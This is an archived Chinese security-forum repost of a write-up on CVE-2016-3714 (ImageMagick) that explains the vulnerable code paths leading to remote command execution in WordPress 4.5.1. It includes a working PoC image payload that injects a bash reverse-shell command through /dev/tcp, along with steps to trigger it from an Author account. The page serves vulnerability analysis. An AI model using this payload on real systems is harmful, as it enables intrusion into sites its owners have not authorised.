@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Write Up: Remote Command Execute in Wordpress 4.5.1</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Write Up: Remote Command Execute in Wordpress 4.5.1</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2017-04-06 10:29:02
+
+<br>
+
+浏览：4290
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Write Up: Remote Command Execute in Wordpress 4.5.1</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-04-06 10:29:02</span>
+<span class="meta_comments"><a href="articles-39134.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">4290</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">From：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fricterz.me%2Fposts%2FWrite%2520Up%3A%2520Remote%2520Command%2520Execute%2520in%2520Wordpress%25204.5.1%3F_%3D1462506058433" target="_blank">https://ricterz.me/posts/Write%20Up:%20Remote%20Command%20Execute%20in%20Wordpress%204.5.1?_=1462506058433</a><br>
+<br>
+留到土司存档<br>
+<br>
+<br>
+<strong>ImageMagick</strong><br>
+<br>
+ImageMagick 昨天曝出 CVE-2016-3714，Java、PHP 的库也受其影响。其中 PHP 的库 Imagick 应用广泛，波及也大。Wordpress 也就是受此漏洞影响出现了 RCE。<br>
+<br>
+这个漏洞很蠢，ImageMagick 在 MagickCore/constitute.c 的 ReadImage 函数中解析图片，如果图片地址是 https:// 开头的，即调用 InvokeDelegate。<br>
+MagickCore/delegate.c 定义了委托，第 99 行定义了要执行的命令。<br>
+最终 InvokeDelegate 调用 ExternalDelegateCommand 执行命令。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024aa0b66e286a359c9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024aa0b66e286a359c9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024fe5ddb16ea7cf182.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024fe5ddb16ea7cf182.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp; MagickCore/delegate.c<br>
+<br>
+为了让大家更清楚的看见：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/170406102439fc8db2a581d1c5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/170406102439fc8db2a581d1c5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+当时我就这个表情..<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024abe5e17ea9f07664.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024abe5e17ea9f07664.png" class="size-full visible animated" width="188px"></a></div><br>
+<br>
+<br>
+至此，一个命令注入就形成了。<br>
+<br>
+<strong>Wordpress</strong><br>
+<br>
+Wordpress 在图像处理的时候默认优先选择 Imagick Library。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/17040610242b01633801449d25.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/17040610242b01633801449d25.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp; wp-includes/media.php:_wp_image_editor_choose<br>
+<br>
+如果能找到一个点，调用了 Imagick 类的话，那么就可以进行命令执行。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024b6aecea304280af4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024b6aecea304280af4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp; wp-includes/media.php:wp_get_image_editor<br>
+<br>
+这个函数实例化了 WP_Image_Editor_Imagick 类。全局 grep 一下 wp_get_image_editor 可以发现几处调用的地方，比如wp_crop_image。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/170406102478a4635bbe6f39e7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/170406102478a4635bbe6f39e7.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp; wp-admin/includes/image.php:wp_crop_image<br>
+<br>
+这样寻找调用这个函数的地方就好了。<br>
+像呆子不开口那样扶了扶镜框，找到一个。要求的最小权限是 Author。<br>
+不是 Unauthorized 就可以利用的 RCE，真是难过啊..<br>
+<br>
+<strong>PoC</strong><br>
+<br>
+用 Author 权限账号登陆，发表文章，插入 Media。<br>
+上传另外一个正常格式的文件：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024abe5e17ea9f07664.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024abe5e17ea9f07664.png" class="size-full visible animated" width="188px"></a></div><br>
+记住 post_id，我这个为 101。 再上传 exp.png，内容为：<div id="code0"><pre><code>push graphic-context<br>
+viewbox 0 0 640 480<br>
+fill 'url(https://example.com/image.jpg"|bash -i &gt;&amp; /dev/tcp/127.0.0.1/2333 0&gt;&amp;1")'<br>
+pop graphic-context</code></pre></div>这个的 post_id 为 102。<br>
+<br>
+接着点击我们正常的那个图片，选择编辑：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024002f3089c19d394e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024002f3089c19d394e.jpg" class="size-full visible animated" width="320px"></a></div><br>
+然后点 Edit Origin。进去打开控制台，随便做一些操作后抓包拿到请求的 URL。直接 Copy as cURL 就好了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/17040610243916c675dd3dae4c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/17040610243916c675dd3dae4c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+再点击坏掉的图片-Edit-Edit Origin，抓包看到请求的 admin-ajax.php，拿出 _ajax_nonce。最后改掉之前 Copy as cURL 内的 _ajax_nonce 和 post_id，下图划框框的地方是要改的地方。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/17040610248843fb53996076bb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/17040610248843fb53996076bb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+回车——啊——<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1704/1704061024dcb71cadb2333e3b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1704/1704061024dcb71cadb2333e3b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+shell 已经躺好了。<br>
+<br>
+<strong>End</strong><br>
+<br>
+大晚上不睡觉写文章，主要是因为蚊子太闹了。<br>
+哎，难过的无以复加，女票还不在。<br>
+话说步骤这么麻烦，能不能写个 exploit 自动化呢？答案是肯定的。<br>
+那么 exp 呢？懒得写了...（</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
